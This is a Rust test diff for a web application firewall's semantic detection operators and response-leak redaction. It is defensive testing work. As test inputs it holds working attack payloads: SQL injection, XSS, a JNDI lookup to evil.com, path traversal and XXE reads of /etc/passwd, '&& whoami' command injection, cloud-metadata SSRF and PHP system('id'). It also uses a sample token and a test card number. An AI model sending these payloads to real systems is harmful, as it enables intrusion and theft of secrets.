@@ -153,3 +153,198 @@ fn directive_values_are_checked() {
         assert!(ModSecurity::from_string(good).is_ok(), "{good}");
     }
 }
+
+#[test]
+fn detect_sqli2_matches_by_tier_and_captures_the_construct() {
+    let rules = r#"
+        SecRule ARGS:q "@detectSQLi2" "id:1,phase:2,pass,log,capture,setvar:tx.construct=%{tx.0}"
+        SecRule ARGS:q "@detectSQLi2 high" "id:2,phase:2,pass,log"
+        SecRule ARGS:q "@detectSQLi2 low" "id:3,phase:2,pass,log"
+        SecRule TX:construct "@streq sql.union_select" "id:4,phase:2,pass,log"
+    "#;
+    let matched = |q: &str| run(rules, Some("application/x-www-form-urlencoded"), q);
+
+    let union = matched("q=-1+union+select+1,2");
+    assert!(
+        ["1", "2", "3", "4"].iter().all(|id| has(&union, id)),
+        "{union:?}"
+    );
+    // A fragment: the default tier takes it, `high` does not.
+    let fragment = matched("q=admin'--");
+    assert!(has(&fragment, "1") && !has(&fragment, "2") && has(&fragment, "3"));
+    let low = matched("q=x'+or+'a");
+    assert!(!has(&low, "1") && has(&low, "3"), "{low:?}");
+    assert!(matched("q=O'Reilly+and+sons").is_empty());
+    // A byte that is not UTF-8 reaches the analyser as itself: 0xA0 separates.
+    assert!(has(&matched("q=1%a0OR%a01=1"), "1"));
+
+    assert!(ModSecurity::from_string(r#"SecRule ARGS "@detectSQLi2 loud" "id:9,pass""#).is_err());
+}
+
+#[test]
+fn semantic_phase_operators_detect_and_capture_constructs() {
+    let rules = r#"
+        SecRule ARGS:q "@detectXSS2" "id:101,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectLookup" "id:102,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectPath" "id:103,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectRCE" "id:104,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectSSTI" "id:105,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectNoSQL" "id:106,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectSSRF" "id:107,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectXXE" "id:108,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectDeser" "id:112,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectLDAP" "id:113,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectXPath" "id:114,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectCode" "id:115,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectSemantic" "id:109,phase:2,pass,log"
+        SecRule ARGS:q "@detectSemantic high decode" "id:110,phase:2,pass,log,capture,setvar:tx.lang=%{tx.1},setvar:tx.tier=%{tx.2},setvar:tx.dec=%{tx.3}"
+        SecRule ARGS:q "@detectSemantic langs=sql,xss high" "id:111,phase:2,pass,log"
+        SecRule ARGS:q "@detectSemantic langs=nosql,!deser" "id:116,phase:2,pass,log"
+        SecRule ARGS:q "@detectSemantic langs=nosql" "id:117,phase:2,pass,log"
+    "#;
+    let matched = |q: &str| run(rules, Some("application/x-www-form-urlencoded"), q);
+
+    assert!(has(&matched("q=%3Cscript%3Ealert(1)%3C/script%3E"), "101"));
+    assert!(has(
+        &matched("q=%24%7Bjndi%3Aldap%3A//evil.com/a%7D"),
+        "102"
+    ));
+    assert!(has(&matched("q=../../etc/passwd"), "103"));
+    assert!(has(&matched("q=127.0.0.1+%26%26+whoami"), "104"));
+    assert!(has(&matched("q=%7B%7B7*7%7D%7D"), "105"));
+    assert!(has(&matched("q=%7B%22%24ne%22%3A%22%22%7D"), "106"));
+    assert!(has(
+        &matched("q=http%3A//169.254.169.254/latest/meta-data/"),
+        "107"
+    ));
+    assert!(has(
+        &matched(
+            "q=%3C!DOCTYPE+x+%5B%3C!ENTITY+a+SYSTEM+%22file%3A///etc/passwd%22%3E%5D%3E%3Cx/%3E"
+        ),
+        "108"
+    ));
+    // Phase 4 dedicated operators (#164): Deser, LDAP, XPath, Code.
+    assert!(has(
+        &matched("q=O%3A8%3A%22stdClass%22%3A1%3A%7Bs%3A1%3A%22a%22%3Bs%3A1%3A%22b%22%3B%7D"),
+        "112"
+    ));
+    assert!(has(
+        &matched("q=*%29%28uid%3D*%29%29%28%7C%28uid%3D*"),
+        "113"
+    ));
+    assert!(has(
+        &matched("q=x%27%5D+%7C+//password+%7C+//a%5B%27"),
+        "114"
+    ));
+    assert!(has(
+        &matched("q=%3C%3Fphp+system%28%27id%27%29%3B+%3F%3E"),
+        "115"
+    ));
+
+    // Transitional compat (#164): `langs=nosql` includes `deser`, while `langs=nosql,!deser` excludes it.
+    let php_deser =
+        matched("q=O%3A8%3A%22stdClass%22%3A1%3A%7Bs%3A1%3A%22a%22%3Bs%3A1%3A%22b%22%3B%7D");
+    assert!(has(&php_deser, "117") && !has(&php_deser, "116"));
+
+    // Double-URL-encoded XSS: raw @detectSemantic misses it, `decode` catches it.
+    let double_xss = matched("q=%25253Cscript%25253Ealert(1)%25253C%25252Fscript%25253E");
+    assert!(!has(&double_xss, "109") && has(&double_xss, "110"));
+
+    // Language filter on @detectSemantic: SSRF does not trigger langs=sql,xss.
+    let ssrf = matched("q=http%3A//169.254.169.254/latest/meta-data/");
+    assert!(has(&ssrf, "109") && !has(&ssrf, "111"));
+
+    // Rich capture groups TX.0..=TX.4 (#167).
+    let cap_rules = r#"
+        SecRule ARGS:q "@detectSemantic medium decode" "id:201,phase:2,pass,capture"
+        SecRule TX:1 "@streq xss" "id:202,phase:2,pass"
+        SecRule TX:2 "@streq high" "id:203,phase:2,pass"
+        SecRule TX:3 "@streq url" "id:204,phase:2,pass"
+        SecRule TX:4 "@contains script" "id:205,phase:2,pass"
+    "#;
+    let caps = run(
+        cap_rules,
+        Some("application/x-www-form-urlencoded"),
+        "q=%253Cscript%253Ealert(1)%253C%252Fscript%253E",
+    );
+    assert!(
+        has(&caps, "201")
+            && has(&caps, "202")
+            && has(&caps, "203")
+            && has(&caps, "204")
+            && has(&caps, "205"),
+        "expected TX.1..=TX.4 capture matches, got {caps:?}"
+    );
+
+    // Canonical shipped ruleset must compile cleanly (#160).
+    let canonical = include_str!("../../../scripts/bench/eval/semantic-rules.conf");
+    assert!(ModSecurity::from_string(canonical).is_ok());
+
+    // Benign query triggers nothing.
+    assert!(matched("q=hello+world+2026").is_empty());
+
+    // Invalid options rejected at load time.
+    for bad in [
+        r#"SecRule ARGS "@detectXSS2 extreme" "id:1,pass""#,
+        r#"SecRule ARGS "@detectSemantic unknownopt" "id:2,pass""#,
+        r#"SecRule ARGS "@detectSemantic langs=" "id:3,pass""#,
+        r#"SecRule ARGS "@detectSemantic langs=bogus" "id:4,pass""#,
+        r#"SecRule RESPONSE_BODY "@detectResponseLeak bogus" "id:5,phase:4,pass""#,
+        r#"SecRule RESPONSE_BODY "@detectResponseLeak max_bytes=0" "id:6,phase:4,pass""#,
+    ] {
+        assert!(ModSecurity::from_string(bad).is_err(), "{bad}");
+    }
+}
+
+#[test]
+fn detect_response_leak_operator_phase4_captures_and_redaction() {
+    let rules = r#"
+        SecRuleEngine On
+        SecResponseBodyAccess On
+        SecResponseBodyMimeType text/plain text/html application/json
+        SecRule RESPONSE_BODY "@detectResponseLeak medium" "id:301,phase:4,pass,capture"
+        SecRule TX:1 "@streq cloud_secret" "id:302,phase:4,pass"
+        SecRule TX:2 "@streq high" "id:303,phase:4,pass"
+        SecRule TX:3 "@contains ***[redacted]" "id:304,phase:4,pass"
+        SecRule TX:3 "@contains 7k9m2p4q8r5s3t6u" "id:305,phase:4,pass"
+        SecRule RESPONSE_BODY "@detectResponseLeak medium pii" "id:306,phase:4,pass"
+    "#;
+    let run_resp = |body: &str| -> Vec<String> {
+        let m = ModSecurity::from_string(rules).expect("rules load");
+        let mut tx = m.new_transaction();
+        tx.process_uri("/api/data", "GET", "HTTP/1.1").unwrap();
+        tx.add_request_header("Host", "example.com").unwrap();
+        tx.process_request_headers().unwrap();
+        tx.process_request_body().unwrap();
+        tx.add_response_header("Content-Type", "application/json")
+            .unwrap();
+        tx.process_response_headers().unwrap();
+        tx.append_response_body(body.as_bytes()).unwrap();
+        tx.process_response_body().unwrap();
+        tx.matched_rules().to_vec()
+    };
+
+    // High-entropy GitHub token leaked in response body: detected & redacted in TX.3.
+    let secret_hits = run_resp(r#"{"token":"ghp_7k9m2p4q8r5s3t6u1v0w2x4y6z8A9B1C3D5E"}"#);
+    assert!(
+        has(&secret_hits, "301")
+            && has(&secret_hits, "302")
+            && has(&secret_hits, "303")
+            && has(&secret_hits, "304")
+            && !has(&secret_hits, "305"),
+        "expected redacted secret capture without raw token, got {secret_hits:?}"
+    );
+
+    // PII card triggers only the opt-in `pii` rule (306), not the default rule (301).
+    let pii_hits = run_resp(r#"{"credit_card":"4532015112830366"}"#);
+    assert!(
+        !has(&pii_hits, "301") && has(&pii_hits, "306"),
+        "expected opt-in PII only, got {pii_hits:?}"
+    );
+
+    // Normal OAuth JWT response triggers nothing.
+    let jwt_hits = run_resp(
+        r#"{"access_token":"eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjMifQ.sig"}"#,
+    );
+    assert!(jwt_hits.is_empty(), "JWT must not FP: {jwt_hits:?}");
+}
